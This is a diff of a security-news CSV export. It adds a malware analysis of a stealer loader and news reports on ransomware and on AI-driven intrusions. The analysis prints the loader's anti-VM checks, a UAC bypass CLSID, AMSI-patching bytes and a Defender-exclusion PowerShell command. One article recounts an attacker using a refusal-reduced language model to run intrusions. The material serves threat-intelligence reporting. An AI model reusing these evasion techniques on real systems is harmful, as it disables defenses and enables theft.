+File Name : payload_resource.exe File Size : 623,349 MD5 : 30b2e4bf1ebd6a403710fc6302d17a2f SHA1 : 1159ebd88c5f01ded940904ab1e9c43a2ed9552a SHA256 : 9cfbc29f6d8e2487da7a477186963b8c1074b506e1251902c00b87f027af6b3a Magic : PE32+ executable for MS Windows 6.00 (GUI), x86-64, 10 sections Import Hash : 694a10f92efdb5ba9c32ad08fff67a41 Compiled Time : Tue Nov 24 15:08:27 2026 UTC PE Sections (10): Name Size SHA256 .text 495,616 a9ed9e37053c1170796980bc8a8e805c4eb2662bfab9d2164f1b8bb512523266 .rdata 12,288 4bcb674ad64f9eeadc767459a759005575acdbfa943693c3e151b6f0b182bb13 .data 512 b22f0afdf1882cafcd799443a8a8d32a769e87a7e42bc85feb8d6d78da621791 .pdata 5,120 51ce526f8ed32d2cbf78738416902f281a50f9c67816935009370e69d7ca4355 .00cfg 512 d5eedac4f79eaf3af848a6707d50201b2df93faaac1a4d5c6c01d6f67265bceb .CRT 512 076a27c79e5ace2a3d47f9dd2e83e4ff6ea8872b3c2218f66c92b89b55f36560 .strenc 512 b878563fb03cd45b3ab3e55ce3f91f83fe8b170cd861ee7932bfcc49802183c7 .tls 5,120 5779bfc6ddbe8348f1cccbad54af4f2295cd08efad4f725b97fd515b3a64dce6 .rsrc 1,024 3e9dcd43ff7965f9fdbf5da6af4c78cf7e52a1e9c527b5d59f0294b011b1d51c .reloc 1,024 77e6c6339bcc95c02cbce2f4f7b2f6ee3396d24f5f28839813f31e14c33c7d2a + 0x7fc00 100,085 e5c2b7ca9a05c03517e876ad08f0a10dbfef8344cf9f3eb8ca842864d0702b6c Version Info : 0409 (English - United States) / 04b0 (Unicode (UTF-16LE)) CompanyName : MS Windows Platform FileDescription : Operating System Service Module FileVersion : 10.7.27952.868 InternalName : sihost OriginalFilename : sihost.exe ProductName : Windows Update Helper ProductVersion : 10.7.27952.868
+
+The final result is a decrypted binary for a malware loader that is either saved to the hard drive, with the metadata above, or injected into memory. This particular binary is a loader for Mops Stealer, acting as a remote-controller with a plugin system. It contains no information stealing code itself but instead relies upon plugins that it downloads during runtime.
+
+Before collecting personal information, the malware first performs extensive checks to avoid automated analysis and detections.
+
+Anti-Virtual Machine (VM) Checks #
+
+The loader will first check for the connected monitor’s refresh rate, using EnumDisplaySettings(), to ensure it’s greater than 50 Hz. Virtual machines typically respond with 0 or other small values.
+
+It will then check for device drivers typically used by virtual machines. If any of these drivers are found running, the malware will immediately exit: VBoxMouse, VBoxGuest, VBoxSF, VBoxVideo, vmmouse, vmhgfs, vm3dmp, vmci, vmxnet, qemupciserial, qemupcivideo, qemupci, prl_boot, prl_eth, prl_fs, prl_memdev, prl_usb_mouse, xen, xenfilt, xenvbd, or vboxdrv.
+
+This is followed by a check for existing device objects \\.\VBoxMiniRdrDN, \\.\HGFS, or \\.\prl_usb_mouse , which are also all used by virtual machine environments.
+
+The malware then checks the _cpuid() against a set of explicit values expected for virtual machines: KVMKVMKVM, VMware, XenVM, prl hyperv, VBox, and QEMU. The malware then performs a comparison for another set of values within any _cpuid() value. These values are: KVM, VMware, Xen, prl, VBox, Hyper, Broadwell, and EPYC.
+
+It will check the graphics capabilities of the system using an uncommon method of querying the Windows Direct3D APIs (Direct3DCreate9(0x20)) for graphics adapter names. It will detect a VM if any explicitly are Microsoft Basic Render Driver, VMware SVGA II, VMware SVGA 3D, VirtualBox Graphics Adapter, VirtualBox WDDM, QXL, Virtio GPU, Hyper-V Video, Parallels Display Adapter, Parallels Display Adapter (WDDM), Citrix Indirect Display Adapter, Standard VGA Graphics Adapter, or anyrun GPU. Additionally, if any adapter contains these terms it will also flag as a VM: VMware, VirtualBox, QXL, Virtio, Hyper-V, Parallels, Citrix, or anyrun.
+
+Finally, it will perform another _cpuid() check and look for any CPU description that contains the terms Broadwell or G6900. The callout to the Intel G6900 is extremely unusual as this is a physical CPU, and is typically found in low-end computers. It is likely that the malware author wanted to avoid automated analysis using cheap, bare-metal computers, or that the author was avoiding infecting their own system.
+
+Anti-Analysis Checks #
+
+While the preceding checks help to prevent detection from within a virtualized or sandbox environment, they don’t stop someone from manually analyzing the code. To slow down this form of analysis, the loader uses a combination of opaque predicates, Mixed Boolean-Arithmetic (MBA) and potentially an Obfuscator-LLVM (Low Level Virtual Machine), or OLLVM, implementation.
+
+OLLVM is a free, open-source add-on for some compilers that adds complexity, fake logic and redundant code paths during compilation. When combined with opaque predicates, these additions make human analysis extremely difficult. With an opaque predicate, a simple set of instructions is divided up with a confusing set of logic checks. The code performs technical algorithms that will always result in a predefined result and path. For instance, before opening a file the code adds a large logic check to decide whether to open it or not. The math is always True, but an analyst who cannot perform the math on the spot has to weigh both options. Add to this Mixed Boolean-Arithmetic, where simple math equations are given extra layers of complexity through large values and unnecessary steps, and you can effectively prevent casual reading of the code, as shown below.
+
+Additionally, more obfuscation is found in how string values are stored. The malware loads its initial configuration settings from internal values that are encrypted using an extensive, multi-stage routine of bitwise rotations and XORing, using the functions shown below. Additionally, each individual string has its own string decryption function, varying only by the expected byte length. For example, str_decrypt() below that decrypts C:\ProgramData\Windows\Microsoft\RuntimeBroker.exe is hardcoded for 51 bytes. There are also separate routines for returning a string and for a decimal number, resulting in hundreds of functions across the various samples just for reading stored values.
+
+In addition, the loader’s core set of strings used for C2 communication is encrypted differently. These values are encrypted with AES-128-CTR with a hardcoded key of 3251aa5755006963048b3806fe31d71d and with each string having its own nonce value. Adding to this complexity, many strings are stored as integer values, such as the three in the screenshot below:
+
+Installation #
+
+Before starting its main functions, the malware will create and compare against a mutex of Global\RuntimeBrokerAds, which prevents it from running more than once.
+
+It then installs itself as C:\ProgramData\Windows\Microsoft\RuntimeBroker.exe, sets its file attributes to Hidden and System, and launches the copy while terminating itself.
+
+While we did not see these functions executed, the malware has the ability to create multiple scheduled tasks, each running the same malware executable file.
+
+With the strings decrypted and the functions analyzed, we see these scheduled tasks referenced in the table below:
+
+Task name
+
+Task folder (task_path)
+
+Trigger
+
+Delay / repetition
+
+SvcRestartTaskWindowsLogins
+
+\Microsoft\Windows\SoftwareProtectionPlatform
+
+Boot
+
+0-second delay
+
+ProgramDataUpdate
+
+\Microsoft\Windows\RegisterDeviceAccountChange
+
+Boot
+
+5-second delay (PT5S)
+
+ScheduledDef
+
+\Microsoft\Windows\EDP
+
+Boot
+
+15-second delay (PT15S)
+
+MicrosoftUpdaterMachineCore
+
+\Microsoft\Location
+
+Repeats every 30 minutes (PT30M)
+
+When the new copy runs, the malware will gain admin privileges using a known User Account Control (UAC) bypass by exploiting the CMSTPLUA COM interface. This allows the malware to run a new executable as admin without notifying the user, and is seen here as a call to CoGetObject() of Elevation:Administrator!new:{3E5FC7F9-9A51-4367-9063-A120244FBEC7}.
+
+In another form of privilege escalation, the malware will attempt to bypass Windows Antimalware Scan Interface (AMSI) controls, which block many PowerShell attacks. The malware hides this operation within a large amount of junk Mixed Boolean-Arithmetic (MBA) code, but it ultimately is reduced to the following operations that open the process memory and overwrite instructions in memory.
+
+1400464bf mov byte [rbp+0x1b6 {amsi_bypass_bytes2}], 0xc0 1400464c6 mov word [rbp+0x1b4 {amsi_bypass_bytes}], 0x3148 140047a62 mov r8, rdi {amsi_bypass_bytes} 140047a65 mov r9, rsi 140047a68 mov qword [rsp+0x20], r10 {var_3a8} 140047a6d call qword [rel WriteProcessMemory]
+
+More specifically, this code overwrites the first three bytes of AmsiOpenSession in its own memory with 48 31 C0 (xor rax, rax). When AMSI attempts to scan a new PowerShell command, it will fail open and the command will continue to run.
+
+Not stopping there, the malware will then modify Windows Defender settings again, creating an exclusion path for itself and using Group Policy’s command line tool to force the update. This is done by creating a thread that simply runs the following command line:
+
+cmd.exe /C powershell -Command ""Add-MpPreference -ExclusionPath 'C:\ProgramData\Windows\Microsoft','C:\ProgramData\Microsoft\Windows'"" && gpupdate /force
+
+C2 Communications #
+
+The primary component of the Mops Stealer loader does not itself find and steal data, but runs a modular C2 framew [truncated for CSV - full text is in the JSON export]"
 f1a737d52041,f1a737d52041,2026-12-07 23:38 UTC,"Attacks, Breaches & Threat Intel",SentinelOne,The Register Security,Identity Security Posture Management; Server & Workload Protection; Vulnerability Management; Threat Intelligence,Article,Now we’re starting to see AI bots fake sign-in credentials after learning from past attacks,https://www.theregister.com/security/2026/12/07/now-were-starting-to-see-ai-bots-fake-sign-in-credentials-after-learning-from-past-attacks/5315159,"“By the third intrusion, against a load-balanced three-node cluster, the threat actor reverse-engineered a proprietary encryption class in under six minutes using only tools...","An unknown attacker used AI tooling to compromise three organizations’ Apereo CAS single sign-on service instances to steal secret keys and other credentials over five days, rapidly adapting to each new environment, “often within seconds,” and executing malicious actions “at machine speed,” according to CrowdStrike’s threat-hunting team. CrowdStrike Counter Adversary Operations spotted the intrusions into a US logistics firm, a multi-national insurance company, and a US insurance provider between October 4 and October 9. The initial access vector in all three was likely an unauthenticated Spring Expression Language (SpEL) injection vulnerability in Apereo Central Authentication Service (CAS) that didn’t have a CVE ID assigned to it, making it more difficult for vulnerability and patch management programs to detect, the team said in a Monday blog. CrowdStrike has since recommended that Apereo request a CVE for the bug, if one hasn’t yet been assigned to the flaw. Apereo didn’t immediately respond to The Register’s inquiries. We will update this story as we learn more details. The security shop assesses “with moderate confidence” that the attacker likely used a custom or fine-tuned language model with cyber capabilities comparable to those of dealignai/MiMo-V2.6-Flash-RL-UNCENSORED – a modified, refusal-reduced version of Xiaomi's open-weight MiMo-V2.6-Flash-RL mixture-of-experts (MoE) model – or Zhipu AI's GLM-5.3, another open-weight model. “By the third intrusion, against a load-balanced three-node cluster, the threat actor reverse-engineered a proprietary encryption class in under six minutes using only tools already present on the host,” CrowdStrike’s threat hunters wrote. The researchers also found no evidence of model refusals or other indications of AI safety mechanisms in the observed activity. The counter adversary team also noted that a few language artifacts suggest a Turkish-speaking operator, but hasn't attributed the activity to a specific individual or named group. Attack 1: US logistics company In the first attack against the logistics company, the intruder broke in via a containerized CAS deployment, running a minimal Alpine container with BusyBox and Java. After gaining initial access and establishing a reverse shell via BusyBox ssl_client, the criminal took a series of steps to ensure that they could move beyond the CAS server, dumping the Lightweight Directory Access Protocol (LDAP) directory with stolen admin credentials, overwriting four account passwords, and generating SSO tickets for six downstream applications. They also repeatedly, and unsuccessfully, attempted to escape the container using a Linux kernel local privilege escalation (LPE) exploit targeting Ubuntu 24.04 (CVE-2026-52910). This is likely because the attacker's executable used a modified, public proof-of-concept attack that supports a different kernel version. The entire attack ran for about three hours from inside a single Docker container. Attack 2: multi-national insurance company The second intrusion occurred on October 5, and lasted just over an hour. The attacker gained remote code execution on two neighboring hosts in the same network belonging to a multinational insurance firm, targeted the CAS Java web application deployed on Apache Tomcat, and ran commands as the tomcat service account. This access allowed the digital crook to steal around 9,000 time-based, one-time password (TOTP) seeds from the Oracle multifactor authentication (MFA) database, Kerberos keytabs, SAML signing keys, and OAuth/JWT signing material. All of this can be used to forge authentication tokens and bypass MFA across every system that CAS federates. The miscreant also added an SSH public key to the tomcat Linux user’s authorized_keys file to establish SSH persistence, and used an SSH reverse tunnel and a Python TLS proxy in an attempt to establish a reverse tunnel through the organization’s corporate HTTP proxy. It’s unclear whether this connection worked. CrowdStrike notes that the attacker did make a mistake during this attack, leaving a private key that grants root access to actor infrastructure on the target’s disk. At the end of this incident, the miscreant executed cleanup commands that removed the tunnel-related tooling, private SSH key, and public SSH key. Attack 3: US insurance firm The third intrusion hit an insurance company and took 74 minutes. After compromising three load-balanced Apereo CAS servers, the attacker reused an identifier associated with an SSH key deployed during the second intrusion, helping CrowdStrike link the incidents. From there - and using only tools already on the server, without any command-and-control channel or persistence mechanism - the intruder: Reverse-engineered their proprietary encryption class and reflectively loaded it to decrypt stored credentials Pivoted into Active Directory Performed Kerberoasting against six service accounts Extracted Local Administrator Password Solution (LAPS) password Exfiltrated a wildcard TLS certificate private key “In all three incidents, the operator almost certainly relied on an LLM-enabled agentic framework to generate and execute most commands, with human intervention at key phase transitions,” according to CrowdStrike’s analysis. Additionally, the three intrusions illustrate how the attacker continuously adapted their LLM-assisted workflow to move faster, with more efficiency, and perform more complex tasks, “learning from the previous attacks and adapting to the scope of each target’s environment.” All of the technical heavy lifting, we’re told, was executed by the AI agent. CrowdStrike’s report follows multiple other warnings and incident reports released over the past week that also show how attackers are increasingly using AI tooling to reverse engineer and exploit bugs soon after they are disclosed - and then also carry out intrusions much more rapidly, sometimes in just minutes, and at scale. “CrowdStrike Counter Adversary Operations assesses that adversaries will likely continue to experiment with implementing AI tooling in their operations to enhance their operational tempo and capabilities,” the security shop said.®"
 82751144a8d4,82751144a8d4,2026-12-07 17:32 UTC,"Attacks, Breaches & Threat Intel",,Bleeping Computer,Endpoint Security; Threat Intelligence,Article,Hackers flood GitHub with fake Windows apps to spread infostealers,https://www.bleepingcomputer.com/news/security/hackers-flood-github-with-fake-windows-apps-in-clickfix-attacks/,Threat actors are flooding GitHub with hundreds of fake repositories impersonating popular Windows applications to distribute information-stealing malware in ClickFix attacks,"Threat actors are flooding GitHub with hundreds of fake repositories impersonating popular Windows applications to distribute information-stealing malware in ClickFix attacks.
 
@@ -1167,78 +1579,6 @@ Hashing is a useful tool, but calling the data “hashed” doesn’t make it pr
 Browse like no one’s watching.
 
 Malwarebytes Privacy VPN encrypts your connection and never logs what you do, so the next story you read doesn’t have to feel personal. Try it free →"
-90e9c71deaa9,90e9c71deaa9,2026-12-07 14:15 UTC,"Attacks, Breaches & Threat Intel",,Help Net Security,AI Security; Identity Security Posture Management; Data Security Posture Management,Article,Netwrix 1Secure maps the identities and credentials behind AI agents,https://www.helpnetsecurity.com/2026/12/07/netwrix-1secure-innovations/,Netwrix has announced it is extending Netwrix 1Secure with innovations to secure agentic AI,"Netwrix has announced it is extending Netwrix 1Secure with innovations to secure agentic AI. Using the new capabilities, now in beta, organizations can discover AI agents across their environments, identify ownership gaps, and see the sensitive data each agent can access.
-
-AI agents are already operating outside the view of IT and security teams, often with access to sensitive data. In Netwrix’s 2026 Data and Identity Security Report, 76% of organizations said they don’t fully govern non-human identities, a category that includes AI agents.
-
-According to Gartner, “Without persistent identities for AI agents and access narrowly scoped to a specific task, overprivileged agents threaten highly destructive, unauthorized actions that can result in business disruption, token waste and reputational damage.”
-
-“Every AI agent acts through an identity with a set of permissions, and those permissions set the limit on what it can expose,” said Grady Summers, CEO of Netwrix.
-
-“Many AI agents inherit access that already exists, including access that was never appropriate to begin with. Netwrix has spent years mapping who can reach sensitive data across identity systems and data stores, and 1Secure now applies that view to AI agents, showing which ones exist, what data each can reach, and which exposures to fix first.”
-
-1Secure helps organizations:
-
-Discover AI agents and uncover shadow AI. Identify agents across more than 30 platforms, including those missing from existing inventories. Each agent has a profile showing its identity, owner, permissions, activity history, and risk level. Integrations with identity providers, infrastructure, and endpoint security tools help identify AI tools and coding agents operating outside approved platforms. Teams can classify tools as approved or disallowed and receive alerts when disallowed tools reappear.
-
-Map the identities and credentials AI relies on. Discover associated access tokens, application registrations, API keys and service principals. Identify risky or long-lived credentials and review recommended remediation steps.
-
-Examine access to sensitive data. Connect agents to their underlying identities and permissions to understand which sensitive data they could expose.
-
-Identify ownership and governance gaps. Find agents without assigned owners, dormant agents and configurations that need review, so teams can assign an owner to each agent and remove the ones no longer in use.
-
-Monitor changes and emerging risks. Receive alerts when an agent gains new privileges or access to sensitive data, or when new credentials are associated with it.
-
-1Secure is delivered as SaaS, with no on-premises database or infrastructure to deploy. Read-only connections allow organizations to assess existing AI deployments without making changes to their environments. Teams can review their inventory, investigate findings, and prioritize risks in the same platform they use to manage identity and data security. Remediation remains under the customer’s control and is performed in the source systems.
-
-“The top concern we hear from customers about AI agents is that sensitive data will be exposed,” said Jeff Warren, Chief Product Officer at Netwrix.
-
-“To manage that risk, organizations need to know how many agents they have, what data those agents can reach and which ones haven’t been approved. We built agentic AI security into 1Secure to give customers that visibility and greater control over how AI is used across their organization.”
-
-Supported AI platforms and environments include:
-
-Microsoft: Entra ID, Copilot Studio, Power Platform, Azure AI Foundry, Agent 365, Logic Apps, Azure Bot Service and SharePoint agents
-
-AI platforms: OpenAI, ChatGPT Enterprise, Anthropic, Mistral, Google Vertex AI, Amazon Bedrock and ElevenLabs voice agents
-
-Business and workflow platforms: Salesforce Agentforce, ServiceNow, Atlassian, Notion, Google Workspace and n8n
-
-Identity and developer platforms: Okta and GitHub
-
-Infrastructure: Kubernetes, Docker and NVIDIA OpenShell
-
-Additional discovery integrations include CrowdStrike, Microsoft Defender for Endpoint, Tanium and Netwrix Endpoint Protector, which provide signals to help identify AI tools and agents operating across endpoints."
-7de32f464ba8,7de32f464ba8,2026-12-07 13:57 UTC,"Attacks, Breaches & Threat Intel",,Help Net Security,Email and Collaboration Security; Identity Security Posture Management; Mobile Security,Article,FIDO Alliance’s PNPV solution aims to make phone verification phishing-resistant,https://www.helpnetsecurity.com/2026/12/07/fido-alliance-pnpv-solution/,"The FIDO Alliance has announced a major new initiative to standardize a Phone Number Possession Verification (PNPV) solution that addresses security, reliability and user...","The FIDO Alliance has announced a major new initiative to standardize a Phone Number Possession Verification (PNPV) solution that addresses security, reliability and user privacy concerns.
-
-It builds on pioneering cryptographic phone number verification concepts and designs from leading mobile OS vendor members of the FIDO Alliance, alongside foundational design work for a phone number possession API. This effort takes direct aim at the exploitable SMS One-Time Password (OTP) to establish a globally interoperable standard for phishing-resistant phone number based identity verification.
-
-This new specification would provide online services a carrier-backed authentication mechanism with cryptographically secure, unique origin-bound proofs. The initiative would establish a stable, pairwise pseudonymous identifier which enables relying parties to benefit from carrier-backed trust without needing to collect the users’ actual phone number, unless required by the organization for communications or regulatory purposes. This enables identity processes like account opening, two-factor authentication and account recovery to be linked to a subscriber identity.
-
-Just as the FIDO Alliance transformed digital security by replacing passwords with passkeys, it is now taking on the industry’s next great vulnerability: phishable SMS OTPs.
-
-Why SMS codes still fall short
-
-Possessing a stable phone number is a highly effective, independent trust signal, that is relied upon by online services across the globe for security as well as proof-of-identity. However, the use of SMS OTPs to validate the possession of the phone number leaves users susceptible to account takeover and social engineering attacks. Despite well-documented security flaws and data breach concerns, SMS OTP remains the most common form of two-factor authentication, used by 83% of US adults who enable MFA.
-
-How Phone Number Possession Verification works
-
-To solve this, the FIDO Alliance has established a dedicated subgroup within its FIDO2 Technical Working Group to develop standardized protocols for phone number possession verification. Unlike current approaches that rely on SMS delivery, the proposed solution leverages carrier-backed cryptographic attestations combined with Zero-Knowledge Proofs (ZKPs) to verify user possession without necessarily exposing the underlying phone number.
-
-Building on innovative work from Google, which first offered cryptographic phone number verification on Android, this initiative and work is being taken on by the FIDO Alliance for industry standardization. The goal is to ensure interoperable verification that works seamlessly across iOS, Android and the web, allowing relying parties to implement a single, ubiquitous solution and prevent industry fragmentation.
-
-What this means for users and developers
-
-This open standardization effort will deliver three core benefits to the ecosystem:
-
-Universal interoperability: To prevent ecosystem fragmentation, the FIDO Alliance will collaborate with other standards organizations and the carrier industry on a standardized solution that works uniformly across the iOS, Android and web platforms. Data minimization: Websites and apps can verify a user possesses a stable phone number over time without actually collecting or storing the sensitive phone number itself. Zero cross-site tracking: The API generates a unique, scoped identifier for every relying party, meaning user activity cannot be tracked across different websites, and mobile carriers never learn which apps a user is interacting with.
-
-Building an interoperable standard
-
-“SMS one-time passcodes are one of the most exploited weak points in online security today. They’re easily phished, intercepted and socially engineered, yet they remain the default way most services check that someone holds a phone number,” said Andrew Shikiar, executive director and CEO, FIDO Alliance.
-
-“This new work demonstrates FIDO’s commitment to adding further trust to passkey authentication signals. You are only as strong as your weakest link, and for too many services that link is still the SMS code. A phishing-resistant, privacy-preserving way to prove phone possession closes that gap.”
-
-Transitioning the internet away from SMS OTPs requires coordinated action across mobile platforms, browsers, network operators, standards organizations, and websites. The FIDO Alliance subgroup will work in parallel with related efforts within the W3C, the Linux Foundation and carrier organizations to refine the proposal for the Phone Number Possession Verification solution, ensuring it meets the rigorous requirements for global adoption."
 9f08d3814f3a,9f08d3814f3a,2026-12-07 14:15 UTC,"Attacks, Breaches & Threat Intel",,The Register Security,Other/General,Article,LG battery biz pulls plug on factories worldwide after cyberattack,https://www.theregister.com/cyber-crime/2026/12/07/lg-battery-biz-pulls-plug-on-factories-worldwide-after-cyberattack/5314932,South Korean battery giant LG Energy Solution has hit the brakes on production at all 15 of its manufacturing facilities worldwide following a cyberattack,"South Korean battery giant LG Energy Solution has hit the brakes on production at all 15 of its manufacturing facilities worldwide following a cyberattack. The Tesla and General Motors supplier said it detected an external attack on its computer systems early Sunday morning and promptly pulled the plug on its networks to prevent the intrusion from spreading. ""As of 3:00 PM today (Dec. 7 Korea Standard Time), seven of our 15 global production facilities have completed system inspection and resumed production,"" an LG Energy Solution spokesperson told The Register. ""The remaining facilities are expected to resume production in phases following safety checks, and we will provide an update on the timing of full resumption once it is confirmed."" LG Energy Solution, which manufactures batteries in South Korea, the US, Canada, Poland, and China, hasn't disclosed which factories remain out of action or when it expects to have its entire manufacturing operation back online. Local media reports suggest ransomware is to blame, although the battery biz has yet to confirm this publicly. The company did not respond to specific questions about the nature of the attack or whether any customer deliveries are affected. In a regulatory filing on Monday, LG Energy Solution said it was still assessing the financial impact of the shutdown. Its South Korean entity alone generated 7.66 trillion won ($5.8 billion) in revenue last year, accounting for 32.4 percent of the battery maker's global revenue. The security snafu may extend well beyond LG's battery business, however. LG CNS, the conglomerate's IT services and cloud computing arm, disclosed on Monday that it too had detected signs of a suspected intrusion on Sunday, this time involving virtual desktop infrastructure (VDI) it operates on behalf of several LG subsidiaries. The IT outfit subsequently blocked access to the affected systems, leaving employees at some LG companies temporarily unable to access their cloud-hosted desktops. In a statement reported by Yonhap, LG CNS said some of those systems had since been restored and it had yet to uncover evidence that personal or customer information was stolen. LG hasn't said whether the same attackers were behind both incidents, nor has either business disclosed how its systems were breached. The battery maker shut down its own networks to contain the attack, and there's no evidence that the crooks had access to the factory floor equipment. South Korea's Ministry of Science and Information and Communication Technology has launched an investigation into both incidents, having received reports from the companies via the Korea Internet and Security Agency (KISA). The cybercrime arm of the Korean National Police Agency is also looking into the intrusion, including whether other businesses under the LG umbrella have been compromised. ""We are continuing to work closely with relevant authorities to investigate the precise circumstances surrounding the incident and the extent of the impact,"" LG Energy Solution told The Register. ""We are maintaining round-the-clock emergency response operations and will make every effort to minimize the impact on our customers and business partners."" The question for the likes of Tesla and GM is how long the battery maker can keep its customers supplied while more than half of its factories are sitting idle. ®"
 7d2d9edad4bb,7d2d9edad4bb,2026-12-07 12:49 UTC,"Attacks, Breaches & Threat Intel",,SecurityWeek,Data Security Posture Management; Threat Intelligence,Article,US Power Giant NRG Reveals Customer Data Theft,https://www.securityweek.com/us-power-giant-nrg-reveals-customer-data-theft/,The cybercrime group is threatening to publish stolen data on December 15,"Houston-based NRG Energy has told the SEC that hackers stole company data, including the personal information of its customers and prospective customers.
 
@@ -2274,7 +2614,7 @@ Robco SpA is one of the many spyware vendors to originate from Italy. In April 2
 Morpheus, which passes off as Fastweb ISP, has been linked to IPS, an Italian company that provides lawful interception tools and other ""turnkey"" solutions for communication monitoring and analysis. The malware is said to have been installed by deliberately blocking the target's mobile data and then deceiving them into installing the app by sending an SMS.
 
 ""It makes up for the absence of zero‑day exploits with an elaborate social‑engineering narrative and a surprisingly large amount of effort spent supporting multiple ROMs, device models, and languages,"" Osservatorio Nessuno said. ""While IPS Intelligence is a well‑known commercial surveillance provider, this is, to our knowledge, the first report linking them to the distribution and operation of spyware."""
-edaf95889ad0,edaf95889ad0,2026-12-04 23:05 UTC,"Attacks, Breaches & Threat Intel",Accenture,Google News: Accenture,Endpoint Security,Article,Accenture Investigates Ransomware Claims Amid Client Data Concerns,https://news.google.com/rss/articles/CBMilAFBVV95cUxQYlZCUVhVdVQzSS1XWUdjam9JUklNSGI2aF94WGloYWF3YmhDMElqaVZrX0ZiaUFEVDlLZ0g3dDJGTTdSVUxvdWpuRFB5ZXdQRkZDVXRzQWdBZHR0QmRCUzZ1X1hONUljWVhPVVdSYjBGMlVlakNwWFppZHU3Wl9JallPdkx2LXVvSzR2ZXJZTlVOdHpN?oc=5,,
+edaf95889ad0,edaf95889ad0,2026-12-04 23:05 UTC,"Attacks, Breaches & Threat Intel",Accenture,Google News: Accenture,Endpoint Security,Article,Accenture Probes Ransomware Claims and Client Data Risks,https://news.google.com/rss/articles/CBMilAFBVV95cUxQYlZCUVhVdVQzSS1XWUdjam9JUklNSGI2aF94WGloYWF3YmhDMElqaVZrX0ZiaUFEVDlLZ0g3dDJGTTdSVUxvdWpuRFB5ZXdQRkZDVXRzQWdBZHR0QmRCUzZ1X1hONUljWVhPVVdSYjBGMlVlakNwWFppZHU3Wl9JallPdkx2LXVvSzR2ZXJZTlVOdHpN?oc=5,,
 4127d0093e2c,4127d0093e2c,2026-12-04 21:30 UTC,"Attacks, Breaches & Threat Intel",,CyberWire Daily,Vulnerability Management,Podcast,A chip off the old supply chain.,https://www.thecyberwire.com/podcasts/daily-podcast/2690/notes,Critical Veeam bugs come under active attack,"Nvidia’s CEO testifies on chip leaks and foreign contacts. The UK bans public-sector ransom payouts. Chrome drops P-256 certificates. Phishers sneak rogue devices into Microsoft 365. Chinese-speaking spies target Moscow and Minsk. Police shutter a crypto laundry. Critical Veeam bugs come under active attack. And the EU puts Meta on notice over scam ads. Our guest is Natalie Silvanovich, Security Engineer from Google's Project Zero, discussing how they encourage faster vulnerability remediation. AI makes work faster…and slower.
 
 Remember to leave us a 5-star rating and review in your favorite podcast app.
@@ -7548,6 +7888,7 @@ The disclosure comes as Recorded Future Insikt Group revealed that GreenJuliett 
 GreenJuliett is assessed to use AI as an assistant, mainly leaning on the technology to find exposed devices, test credentials, and write scripts. Furthermore, infrastructure believed to be used by GreenJuliett-linked operators has been used to host a LiteLLM configuration, while also communicating with servers hosting Anthropic's Claude via an anonymization network.
 
 ""Our network data suggests the group is also working to add internet-of-things (IoT) and CCTV devices to its list,"" Recorded Future said. ""AI shortens the time it takes to identify vulnerable device types and write targeting scripts, and GreenJuliett has moved it from individual accounts into its operating environment."""
+2bac7eb201a6,a1d1525e195c,2026-12-03 05:43 UTC,"Attacks, Breaches & Threat Intel",Accenture,Google News: Accenture,N/A,Article,"Foxconn, Accenture Confirm Breaches: $15M Ask, 35 GB Claim",https://news.google.com/rss/articles/CBMilwFBVV95cUxOMmRheVpZazYtSm1KQkpQNm5pXzlxd3RjYk00ZjBxRy1kOTFDUWpvTnRsdFB6bDMtN3NXalVlOFUxN3VmaHd3V2ZVclpvTWZvTmFIeWp2WGt0aTFuTktMMW1OZW9xSUgzVFpYNmxBT1lqUUZfWENQNjhFU1Yxa0lnbXZKZE95cUNQc28wc2lxekdzcEpSQjh3?oc=5,,
 62d540e66781,62d540e66781,2026-12-03 05:33 UTC,"Attacks, Breaches & Threat Intel",Accenture,Google News: Accenture,Endpoint Security; Threat Intelligence,Article,Accenture and Foxconn hit by INC and WhiteArmor Ransomware Gangs in separate Cyberattacks,https://news.google.com/rss/articles/CBMiyAFBVV95cUxOdnJBVG5PbllJTVpOWEpGX3NtcEllelQyQkpPeUpQT0hqZFV0dlhFOC1pS2lYOEgwell0YlhZY0ZyNmVjQlRoUUY2RGpybnMwMndTSmpEbHZuTFphd3paRGNlTlo4V1p2dU5BNTQxdkczVHpKcWFuaHVfOWpOcVp1NzNmdUFaWERLalBPZ1JOa0JOejJNb1poWV9wRjcwdGJxc0tNMXdoVExnbTRWTVRaR2l3cGZnOVY0ZDljWmpRM1lGM3hKdExvVQ?oc=5,,
 264e4d6bd762,264e4d6bd762,2026-12-03 03:17 UTC,"Attacks, Breaches & Threat Intel",,SANS ISC,Other/General,Article,"[Guest Diary] Shell probes exposed a potential honeypot fingerprint, (Thu, Dec 3rd)",https://isc.sans.edu/diary/rss/33546,An ISC diary describes other ways attackers exploit Cowrie's simulation gaps to identify it [2],"[This is a Guest Diary by Trevor Renner, an ISC intern as part of the SANS.edu Bachelor's Degree in Applied Cybersecurity (BACS) program [1].
 
@@ -9642,47 +9983,6 @@ Operate through disruption
 ""This campaign identifies six concrete defensive steps organizations can implement to strengthen resilience, protect critical infrastructure, and keep essential services running,"" FBI Director Kash Patel said. ""Our objective is clear: help organizations stay prepared, respond faster, and streamline reporting so potential cyber intrusions are brought to the attention of those equipped to respond immediately.""
 
 In recent months, governments around the world have warned about the rise and proliferation of open-source, AI-enabled penetration tools, such as ARTEX, CAIRN, and PentAGI, which allow bad actors to identify and exploit security flaws in web-facing systems."
-a0a2d5b450cb,a0a2d5b450cb,2026-12-02 00:00 UTC,"Attacks, Breaches & Threat Intel",CrowdStrike,CrowdStrike Blog,AI Security; Endpoint Security,Article,How CrowdStrike SafeMind Decision Models Catch Malicious Prompts at Scale,https://www.crowdstrike.com/en-us/blog/crowdstrike-safemind-decision-models-catch-malicious-prompts/,"SDM, which has seen real traffic during training, serves both with one threshold: few false alarms on traffic and a high detection rate on attack-heavy sets","Choosing the Threshold on Production Traffic
-
-A decision model returns a continuous score rather than a verdict, so its threshold can be set at any operating point. This is a big advantage for security teams, who can decide how many false alarms they can afford and tune to it. But it raises a question: Where to set it?
-
-Benchmarks consist mostly of malicious prompts, while production traffic is overwhelmingly benign, so a threshold chosen on a benchmark says little about the false alarms it will raise in production. We chose each model's threshold on real-world traffic, at one false alarm per 10,000 prompts (0.01%). All evaluation traffic is deduplicated and separated from training by time.
-
-At that rate, a flagged prompt is about 2.5 times as likely to be malicious for SDM as for the encoder. This was measured on production traffic, with every prompt flagged by any of the models labeled by two LLM annotators and disagreements resolved by human review. The same threshold, applied unchanged to the labeled evaluation sets, more than doubles the encoder's detection rate.
-
